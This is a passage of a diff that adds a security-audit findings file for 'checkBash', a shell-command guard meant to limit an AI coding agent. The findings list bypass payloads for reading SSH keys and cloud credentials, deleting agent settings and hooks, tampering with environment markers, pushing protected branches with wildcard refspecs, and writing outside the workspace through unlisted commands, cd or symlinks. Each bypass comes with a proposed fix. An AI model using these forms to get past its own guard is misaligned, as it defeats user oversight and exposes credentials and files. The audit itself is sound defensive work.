+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/bash.ts",
+        "line": 130,
+        "scope": "collectRedirect",
+        "description": "Redirects without `>` return early, so `< ~/.ssh/id_rsa` is never recorded."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 80,
+        "scope": "SECRET_PATHS",
+        "description": "/(^|\\/)\\.ssh\\// requires a slash after .ssh, so the directory itself does not match."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 232,
+        "scope": "checkBash",
+        "description": "Only defined literal args are tested; `$HOME/...` is undefined and skipped."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 232,
+        "description": "cmd.args.some((a) => a && SECRET_PATHS.some(...))."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 80,
+        "description": "Trailing-slash requirement."
+      },
+      {
+        "file": "packages/policy/src/bash.ts",
+        "line": 130,
+        "description": "if (!op.includes('>')) return;"
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 560,
+        "description": "Refused: SSH keys, cloud credentials."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The script is chosen by an AI agent running in a space (lower trust than the user, possibly steered by prompt injection from repo or ticket content)."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is not yet wired into an agent hook (plan D7.2); today the effect is a wrong allow decision from the library contract that the hook will rely on."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An agent wants the user private SSH key or cloud credentials, which `cat ~/.ssh/id_rsa` is refused for.",
+      "payloads": [
+        "cat $HOME/.ssh/id_rsa",
+        "cat < ~/.ssh/id_rsa",
+        "tar -cf /tmp/k.tar ~/.ssh",
+        "cd ~/.ssh && cat id_rsa",
+        "cat ~/.ss?/id_rsa",
+        "cat ~/.aws/credential*",
+        "cat ~/.ssh/id_rsa"
+      ],
+      "instructions": [
+        "Run agents/v-policy-fs/artifacts/harness.mts with the target's tsx loader inside the audit sandbox; it calls await initBash() and then checkBash(script, ctx) with ctx { mode: 'space', spaceRoot: '/w/space', branch: 'feat-x', struktHome: '/h/strukt', checksPassed: true, home: '/Users/me' } (mode varied where stated). Nothing is executed as bash.",
+        "See group c5_secrets against the control `cat ~/.ssh/id_rsa`; parse dump `redirect_in` shows cat with no args and no writes.",
+        "Recorded output: agents/v-policy-fs/artifacts/results.json."
+      ],
+      "observed_result": "All six bypass forms -> allow; control -> deny (secrets). In bash each form reads the same key or credential file."
+    },
+    "remediation": {
+      "strategy": "Deny when any arg is runtime-built and the command is not trivially safe, collect input redirects as reads, match `.ssh` with or without a trailing component, treat glob words as unverifiable, and resolve relative args against a tracked cwd (see the write-path finding).",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "const SECRET_PATHS = [\n  /(^|\\/)\\.ssh(\\/|$)/,\n  /(^|\\/)\\.aws(\\/|$)/,\n  /(^|\\/)\\.config\\/gcloud(\\/|$)/,\n  /(^|\\/)\\.netrc$/,\n  /(^|\\/)\\.docker\\/config\\.json$/,\n  /Library\\/Keychains(\\/|$)/,\n];\n// in checkBash: check [...cmd.args, ...cmd.reads] and treat undefined or glob args as a deny when they could name a secret path\n    if ([...cmd.args, ...cmd.reads].some((a) => a === undefined ? /\\$(HOME|\\{HOME\\})|~/.test(cmd.text) : SECRET_PATHS.some((re) => re.test(expandHome(a, ctx)))))\n      return deny('secrets', 'SSH keys and cloud credentials are off limits.');"
+        },
+        {
+          "file_name": "packages/policy/src/bash.ts",
+          "fixed_code": "// collectRedirect: record `<` destinations in a new SimpleCommand.reads array instead of returning early\n  if (!op.includes('>')) { if (op === '<') reads.push(literal(node.childForFieldName('destination'))); return; }"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not reachable by a live agent until the D7.2 hook lands; once wired, the bypass is a one-line command any agent could produce, including unintentionally."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Disclosure of the user private SSH key or cloud credentials to the agent and whatever it sends output to."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Every form reproduced against a paired deny control; the shell semantics are standard."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/strukt-env-marker-forms",
+    "title": "STRUKT_* marker tampering is only caught as a shell assignment or `env -u NAME`",
+    "description": "The tampering check looks at variable_assignment nodes and at `env -u NAME` with a separate argument. `env STRUKT_MODE=space npm test` (the assignment is a plain word argument to env), `env -i npm test` (clears every marker), `env -uSTRUKT_MODE npm test` (attached option, accepted by macOS env), `printf -v STRUKT_MODE space` and `read STRUKT_MODE <<< space` (bash builtins that set variables) are allowed. `env --unset=` also passes but is a GNU-only spelling.",
+    "root_cause": "bash.ts derives assigns only from variable_assignment nodes and unsets only from the exact pair `-u NAME` after env; rules.ts:205 checks only those arrays.",
+    "intended_behavior": "Plan s-policy Tampering: STRUKT_* env markers can not be changed or removed by the agent.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Library entry that decides whether an AI agent may run a bash script; the planned PreToolUse hook (D7.2) will call it with agent-chosen text."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/bash.ts",
+        "line": 89,
+        "scope": "walk",
+        "description": "unsets for env are only taken when args[i-1] === '-u'; `STRUKT_MODE=space` stays a plain arg."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 205,
+        "scope": "checkBash",
+        "description": "Only assigns/unsets are tested against /^STRUKT_/."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/bash.ts",
+        "line": 85,
+        "description": "assigns only from variable_assignment children."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 205,
+        "description": "Tampering check over assigns and unsets."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 559,
+        "description": "Refused: STRUKT_* env markers."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The script is chosen by an AI agent running in a space (lower trust than the user, possibly steered by prompt injection from repo or ticket content)."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is not yet wired into an agent hook (plan D7.2); today the effect is a wrong allow decision from the library contract that the hook will rely on."
+      },
+      {
+        "kind": "data_state",
+        "description": "Impact depends on what later deliveries use the markers for; no consumer exists in source today."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An agent runs a child process with Strukt markers changed or removed so that tooling keyed on them behaves as if outside Strukt or in another mode.",
+      "payloads": [
+        "env STRUKT_MODE=space npm test",
+        "env -i npm test",
+        "env -uSTRUKT_MODE npm test",
+        "printf -v STRUKT_MODE space",
+        "read STRUKT_MODE <<< space",
+        "STRUKT_MODE=space npm test",
+        "env -u STRUKT_MODE npm test"
+      ],
+      "instructions": [
+        "Run agents/v-policy-fs/artifacts/harness.mts with the target's tsx loader inside the audit sandbox; it calls await initBash() and then checkBash(script, ctx) with ctx { mode: 'space', spaceRoot: '/w/space', branch: 'feat-x', struktHome: '/h/strukt', checksPassed: true, home: '/Users/me' } (mode varied where stated). Nothing is executed as bash.",
+        "See group c7_env_markers against controls `STRUKT_MODE=space npm test` and `env -u STRUKT_MODE npm test`.",
+        "Recorded output: agents/v-policy-fs/artifacts/results.json."
+      ],
+      "observed_result": "The five bypass forms -> allow; both controls -> deny (tampering)."
+    },
+    "remediation": {
+      "strategy": "For env, treat any NAME=value arg and -u/-uNAME/--unset as assigns/unsets and deny -i; for printf -v, read, mapfile and declare -n, treat their variable operand as an assignment.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/bash.ts",
+          "fixed_code": "    const unsets = name === 'env'\n      ? args.flatMap((a, i) => (a?.startsWith('-u') && a.length > 2 ? [a.slice(2)] : a?.startsWith('--unset=') ? [a.slice(8)] : args[i - 1] === '-u' && a ? [a] : []))\n      : [];\n    if (name === 'env') {\n      for (const a of args) if (a && /^[A-Za-z_][A-Za-z0-9_]*=/.test(a)) assigns.push(a);\n      if (args.some((a) => a === '-i' || a === '-' || a === '--ignore-environment')) unsets.push('STRUKT_*');\n    }\n    if ((name === 'printf' && args[0] === '-v') || name === 'read' || name === 'mapfile')\n      for (const a of args) if (a && /^STRUKT_/.test(a)) assigns.push(a);"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not reachable by a live agent until the D7.2 hook lands; once wired, the bypass is a one-line command any agent could produce, including unintentionally."
+      },
+      "impact": {
+        "score": "low",
+        "reason": "Markers only affect the child process environment and nothing in source consumes them yet; no concrete damage is demonstrated."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Decisions reproduced; env and bash builtin semantics are standard (macOS env accepts -uNAME via getopt)."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/tampering-descendant-only-match",
+    "title": "Agent-settings tampering rule misses the .claude folder itself, the hooks folder, .strukt, and case variants",
+    "description": "writableTarget denies only when the path relative to the space matches `^\\.claude\\/(settings[^/]*\\.json|hooks\\/)` or `^\\.strukt\\/rules`. Deleting or replacing an ancestor is allowed (`rm -rf .claude`, `rm -rf .claude/hooks`, `rm -rf .strukt`), and on the default case-insensitive APFS volume `echo {} > .Claude/Settings.json` or `.CLAUDE/settings.json` overwrites the managed settings while passing the case-sensitive regex. Globs (`rm .claude/setting?.json`) also pass.",
+    "root_cause": "The regex at rules.ts:69 matches only descendants with exact lowercase spelling; it neither treats a target that contains the protected paths (an ancestor) as tampering nor compares case-insensitively.",
+    "intended_behavior": "Plan s-policy Tampering: agent settings and hooks, Strukt state and rules can not be changed by the agent, by any path that reaches them.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Library entry that decides whether an AI agent may run a bash script; the planned PreToolUse hook (D7.2) will call it with agent-chosen text."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 67,
+        "scope": "writableTarget",
+        "description": "rel computed lexically from spaceRoot."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 69,
+        "scope": "writableTarget",
+        "description": "`.claude`, `.claude/hooks` and `.Claude/Settings.json` fail the regex, so line 71 returns ALLOW."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 69,
+        "description": "/^\\.claude\\/(settings[^/]*\\.json|hooks\\/)/.test(rel) || /^\\.strukt\\/rules/.test(rel)"
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 559,
+        "description": "Refused: agent settings and hooks, strukt state and rules."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The script is chosen by an AI agent running in a space (lower trust than the user, possibly steered by prompt injection from repo or ticket content)."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is not yet wired into an agent hook (plan D7.2); today the effect is a wrong allow decision from the library contract that the hook will rely on."
+      },
+      {
+        "kind": "environmental_dependency",
+        "description": "Case variants need a case-insensitive volume (the macOS default); ancestor deletion works on any volume."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An agent removes or replaces the space agent settings or hooks that Strukt manages, for example to drop a guard hook or install permissive settings.",
+      "payloads": [
+        "rm -rf .claude/hooks",
+        "rm -rf .claude",
+        "rm -rf .strukt",
+        "echo {} > .Claude/Settings.json",
+        "echo {} > .CLAUDE/settings.json",
+        "rm .claude/setting?.json",
+        "echo x > .claude/settings.json",
+        "rm -rf .claude/hooks/a.sh"
+      ],
+      "instructions": [
+        "Run agents/v-policy-fs/artifacts/harness.mts with the target's tsx loader inside the audit sandbox; it calls await initBash() and then checkBash(script, ctx) with ctx { mode: 'space', spaceRoot: '/w/space', branch: 'feat-x', struktHome: '/h/strukt', checksPassed: true, home: '/Users/me' } (mode varied where stated). Nothing is executed as bash.",
+        "See group c4_tampering against controls `echo x > .claude/settings.json` and `rm -rf .claude/hooks/a.sh`. The hunter payload `cp -r evil /w/space/.claude` was not kept: it only reaches settings when the copied tree contains settings files and .claude is absent, so it adds nothing beyond `rm -rf .claude`.",
+        "Recorded output: agents/v-policy-fs/artifacts/results.json."
+      ],
+      "observed_result": "All six bypass forms -> allow; both controls -> deny (tampering)."
+    },
+    "remediation": {
+      "strategy": "Compare case-insensitively and deny a target that is a protected path, inside it, or an ancestor of it; treat glob words as unverifiable.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "const PROTECTED_IN_SPACE = ['.claude/settings.json', '.claude/settings.local.json', '.claude/hooks', '.strukt/rules'];\n// in writableTarget, inside the space:\n    const r = rel.toLowerCase();\n    if (PROTECTED_IN_SPACE.some((p) => r === p || r.startsWith(p + '/') || p.startsWith(r + '/')) || /^\\.claude\\/settings[^/]*\\.json$/.test(r))\n      return deny('tampering', 'Agent settings and hooks are managed by Strukt.');"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not reachable by a live agent until the D7.2 hook lands; once wired, the bypass is a one-line command any agent could produce, including unintentionally."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Removing or replacing managed agent settings and hooks can disable the guard layer for later turns, but the effect is confined to that space."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Reproduced with paired deny controls; case-insensitive APFS is the macOS default, which is stated as a condition."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/wildcard-refspec-unchecked",
+    "title": "Glob refspecs push every branch, including protected ones",
+    "description": "A refspec such as 'refs/heads/*:refs/heads/*' pushes all local branches, including main, and with --prune deletes remote branches with no local counterpart. The guard checks the literal destination '*' against protected names, finds no match and allows it.",
+    "root_cause": "rules.ts:134-136 takes the literal destination text and passes it to isProtected; glob refspecs are never expanded or refused.",
+    "intended_behavior": "Plan s-policy: pushes to protected branches, including refspec tricks, and pushing every branch are refused.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Agent-supplied bash script enters the guard; parseBash returns simple commands with literal name and args."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 134,
+        "scope": "checkGit",
+        "description": "dst = 'refs/heads/*'."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 136,
+        "scope": "checkGit",
+        "description": "isProtected('refs/heads/*') is false; push allowed."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 134,
+        "description": "Destination taken literally."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 36,
+        "description": "isProtected strips refs/heads/ and compares names; '*' matches nothing."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 125,
+        "description": "--all/--mirror are refused, but the equivalent glob refspec is not."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authentication_level",
+        "description": "The command is issued by an AI agent running in a space (lower trust than the user), for example after reading attacker-written repository or ticket content."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is a library contract today; it is not wired into an agent PreToolUse hook until plan step D7.2, so no live agent is affected yet."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An AI agent in a space whose commands pass through checkBash, trying to (or induced to) push to a protected branch, force-push a shared branch, rename the branch or merge a PR, which the policy reserves for the user.",
+      "payloads": [
+        "git push origin 'refs/heads/*:refs/heads/*'",
+        "git push --prune origin 'refs/heads/*:refs/heads/*'"
+      ],
+      "instructions": [
+        "Dummy context {mode:'space', spaceRoot:'/w/space', branch:'feat-x', struktHome:'/h/strukt', checksPassed:true, home:'/Users/me'}.",
+        "Re-run: in the audit sandbox, `await initBash()` then call checkBash(payload, ctx) from packages/policy/src/index.ts for each payload; observed decisions are in agents/v-policy-git/artifacts/results.json.",
+        "Real git 2.50.1 behaviour was checked offline against a local bare remote fixture; per-command remote ref changes are in agents/v-policy-git/artifacts/gitsem.out."
+      ],
+      "observed_result": "Both returned ALLOW. With real git both pushed every local branch and advanced the remote's main (the non-fast-forward 'other' was rejected, so git exited 1 after updating the rest)."
+    },
+    "remediation": {
+      "strategy": "Refuse any refspec containing '*' (git's only glob character in refspecs).",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "// in the loop at line 133\nif (spec.includes('*')) return deny('protected-push', 'Pushing with a wildcard refspec isn\u2019t allowed; name the branch.');"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not wired to any agent hook yet (D7.2); once wired, an agent must choose or be steered to the alternate form, which is cheap and well known."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Equivalent to the refused --all push; updates protected branches in one command, demonstrated against a local remote."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Guard decisions and real git effects reproduced locally."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/write-detection-command-denylist",
+    "title": "Writes are detected only for 11 named commands, sed -i and `>` redirects; other writers pass unchecked",
+    "description": "Write targets come from output redirects, the WRITE_COMMANDS map (rm, rmdir, mv, cp, touch, mkdir, tee, ln, chmod, chown, truncate) and `sed -i`. Every other file-writing command is allowed with any destination: `dd of=`, `curl -o`, `wget -O` (including into Strukt state), `install`, `tar -C`, `rsync`, `sort -o`, `find -delete`, sed `w` commands, BSD `sed -I`, `defaults write`, `crontab`, and interpreter one-liners such as `python3 -c` and `node -e`. Destination flags of listed commands are also dropped (GNU `cp -t`, `--target-directory=`, `sed --in-place`), though those spellings are GNU-only and fail with the stock macOS tools.",
+    "root_cause": "Write detection in checkBash is a denylist of command names with per-command positional heuristics (rules.ts:88-100, 211-217); commands not in the map contribute no targets, and flags carrying a destination are filtered out with every other `-` argument.",
+    "intended_behavior": "Plan s-policy refuses writes outside the space (except temp, reference copies) and tampering with Strukt state; this must hold whichever command performs the write.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Library entry that decides whether an AI agent may run a bash script; the planned PreToolUse hook (D7.2) will call it with agent-chosen text."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 88,
+        "scope": "WRITE_COMMANDS",
+        "description": "Fixed map of 11 commands; each extractor drops all args starting with `-`."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 211,
+        "scope": "checkBash",
+        "description": "Targets are added only when basename(name) is in the map; sed handled separately for `-i` only."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 218,
+        "scope": "checkBash",
+        "description": "With no targets, the write check loop is empty and the command is allowed."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 88,
+        "description": "WRITE_COMMANDS map."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 216,
+        "description": "sed in-place detection only for '-i' / '-i*'."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 558,
+        "description": "Refused: writes outside the space."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The script is chosen by an AI agent running in a space (lower trust than the user, possibly steered by prompt injection from repo or ticket content)."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is not yet wired into an agent hook (plan D7.2); today the effect is a wrong allow decision from the library contract that the hook will rely on."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An agent writes or deletes files outside the space, or overwrites Strukt state, using a writer the guard does not know.",
+      "payloads": [
+        "dd if=evil of=/Users/me/.zshrc",
+        "curl -o /Users/me/.zshrc https://example.invalid/x",
+        "wget -O /h/strukt/strukt.db https://example.invalid/x",
+        "install -m 755 evil /Users/me/bin/git",
+        "tar -xf a.tar -C /Users/me",
+        "rsync -a evil/ /Users/me/",
+        "sed -I \"\" s/a/b/ /Users/me/.zshrc",
+        "sed 's/a/a/w /Users/me/.zshrc' f",
+        "sort -o /Users/me/.zshrc a",
+        "find /Users/me/proj -delete",
+        "python3 -c \"import shutil;shutil.rmtree('/Users/me/proj')\"",
+        "node -e \"require('fs').writeFileSync('/h/strukt/rules.json','{}')\"",
+        "cp -t /Users/me/x a.txt",
+        "echo x > /Users/me/.zshrc",
+        "rm -rf /Users/me/proj"
+      ],
+      "instructions": [
+        "Run agents/v-policy-fs/artifacts/harness.mts with the target's tsx loader inside the audit sandbox; it calls await initBash() and then checkBash(script, ctx) with ctx { mode: 'space', spaceRoot: '/w/space', branch: 'feat-x', struktHome: '/h/strukt', checksPassed: true, home: '/Users/me' } (mode varied where stated). Nothing is executed as bash.",
+        "See group c1_write_denylist against controls `echo x > /Users/me/.zshrc` and `rm -rf /Users/me/proj`. No network request is made; the curl/wget URLs are never fetched.",
+        "Recorded output: agents/v-policy-fs/artifacts/results.json."
+      ],
+      "observed_result": "All 17 payloads in c1_write_denylist -> allow (including writes into /h/strukt, the Strukt state folder); both controls -> deny (writes-outside)."
+    },
+    "remediation": {
+      "strategy": "Move write detection to an allowlist: in space mode, commands not known to be read-only or known writers with modeled destinations are refused or sent for approval; at minimum add destination extractors for the common writers and for destination flags, and treat interpreter `-c`/`-e` code as opaque.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "const DEST_FLAGS: Record<string, RegExp> = { cp: /^(-t|--target-directory=?)/, mv: /^(-t|--target-directory=?)/, ln: /^(-t|--target-directory=?)/, install: /^(-t|--target-directory=?)/, curl: /^(-o|--output=?)$/, wget: /^(-O|--output-document=?)$/, sort: /^(-o|--output=?)$/, tar: /^(-C|--directory=?)$/, unzip: /^-d$/ };\nconst INTERPRETERS = /^(python3?|node|perl|ruby|osascript|php)$/;\n// in checkBash, before the targets loop:\n    if (name && INTERPRETERS.test(name) && cmd.args.some((a) => a === '-c' || a === '-e' || a === '-pi'))\n      return deny('obfuscation', 'Inline interpreter code can\u2019t be checked.');\n    if (name === 'dd') targets.push(...cmd.args.filter((a) => a?.startsWith('of=')).map((a) => a!.slice(3)));\n    if (name === 'install' || name === 'rsync') targets.push(...WRITE_COMMANDS.cp!(cmd.args as string[]));\n    if (name === 'find' && cmd.args.some((a) => a === '-delete' || a === '-exec' || a === '-execdir')) targets.push(...(cmd.args.filter((a) => a && !a.startsWith('-')).slice(0, 1) as string[]));\n    const flag = name ? DEST_FLAGS[name] : undefined;\n    if (flag) cmd.args.forEach((a, i) => { if (a && flag.test(a)) targets.push(a.includes('=') ? a.split('=')[1] : cmd.args[i + 1]); });"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not reachable by a live agent until the D7.2 hook lands; once wired, the bypass is a one-line command any agent could produce, including unintentionally."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Arbitrary writes and deletions outside the worktree, including the Strukt state folder (database, rules) and shell startup files, limited to what the user uid can already write."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Reproduced with paired deny controls; macOS-native payloads (dd, curl -o, tar -C, sed -I, install, rsync) are real, and GNU-only spellings are flagged as such."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/rules/write-path-lexical-no-cwd-symlink",
+    "title": "Relative write targets are resolved against the space root even after `cd`, and symlinks made in the space are not followed",
+    "description": "writableTarget resolves every relative target against ctx.spaceRoot and checks containment lexically. `cd /Users/me && rm -rf proj` is allowed (the target looks like /w/space/proj) while `rm -rf /Users/me/proj` is denied; `cd /h/strukt && rm strukt.db` deletes Strukt state. A symlink the agent creates inside the space (`ln -s /Users/me link`, allowed because the link itself is inside) makes `echo x > link/.zshrc` write /Users/me/.zshrc.",
+    "root_cause": "checkBash keeps no working-directory state across commands (cd, pushd, subshell cd) and writableTarget uses path.resolve/path.relative without realpath, so the checked path differs from the path the shell and kernel will use.",
+    "intended_behavior": "Plan s-policy refuses writes outside the space; the decision must be about the file that will actually be written.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Library entry that decides whether an AI agent may run a bash script; the planned PreToolUse hook (D7.2) will call it with agent-chosen text."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 203,
+        "scope": "checkBash",
+        "description": "Each command is checked independently; `cd` changes nothing in the policy state."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 57,
+        "scope": "writableTarget",
+        "description": "path.resolve(ctx.spaceRoot, p) for every relative target regardless of earlier cd."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 52,
+        "scope": "inside",
+        "description": "Lexical path.relative containment; a symlink component inside the space is not resolved."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 57,
+        "description": "Resolution base is always spaceRoot."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 51,
+        "description": "inside() is purely lexical."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 558,
+        "description": "Refused: writes outside the space."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The script is chosen by an AI agent running in a space (lower trust than the user, possibly steered by prompt injection from repo or ticket content)."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is not yet wired into an agent hook (plan D7.2); today the effect is a wrong allow decision from the library contract that the hook will rely on."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An agent deletes or overwrites files outside the space by changing directory first or through a symlink it creates.",
+      "payloads": [
+        "cd /Users/me && rm -rf proj",
+        "cd ~ && echo x > .zshrc",
+        "cd /h/strukt && rm strukt.db",
+        "ln -s /Users/me link && echo x > link/.zshrc",
+        "ln -s /h/strukt s && rm -rf s/strukt.db",
+        "rm -rf /Users/me/proj"
+      ],
+      "instructions": [
+        "Run agents/v-policy-fs/artifacts/harness.mts with the target's tsx loader inside the audit sandbox; it calls await initBash() and then checkBash(script, ctx) with ctx { mode: 'space', spaceRoot: '/w/space', branch: 'feat-x', struktHome: '/h/strukt', checksPassed: true, home: '/Users/me' } (mode varied where stated). Nothing is executed as bash.",
+        "See group c3_cwd_symlink against the control `rm -rf /Users/me/proj`.",
+        "Recorded output: agents/v-policy-fs/artifacts/results.json."
+      ],
+      "observed_result": "All five cd/symlink payloads -> allow; control -> deny (writes-outside)."
+    },
+    "remediation": {
+      "strategy": "Track cwd across the command list (deny or mark opaque when cd/pushd has a target outside the space or a runtime-built one), and at decision time resolve the deepest existing ancestor of each target with fs.realpathSync before the containment check; deny creating symlinks whose target is outside the space.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/rules.ts",
+          "fixed_code": "import { realpathSync } from 'node:fs';\nfunction real(p: string): string {\n  let cur = p; const tail: string[] = [];\n  for (;;) { try { return path.join(realpathSync(cur), ...tail.reverse()); } catch { tail.push(path.basename(cur)); const up = path.dirname(cur); if (up === cur) return p; cur = up; } }\n}\n// in checkBash, before the loop: let cwd = ctx.spaceRoot;\n//   if (name === 'cd' || name === 'pushd') { const t = cmd.args[0]; if (t === undefined) return deny('obfuscation', 'A path built at runtime can\u2019t be checked.'); cwd = path.resolve(cwd, expandHome(t, ctx)); continue; }\n// in writableTarget(p, ctx, cwd): const target = real(path.resolve(cwd, expandHome(p, ctx)));\n// and for ln -s: deny when the link target resolves outside the space."
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not reachable by a live agent until the D7.2 hook lands; once wired, the bypass is a one-line command any agent could produce, including unintentionally."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Deletion or overwrite of user files and Strukt state outside the worktree with ordinary commands, limited to what the user uid can write."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Reproduced with a paired deny control; cd and symlink resolution semantics are standard."
+    }
+  }
+]
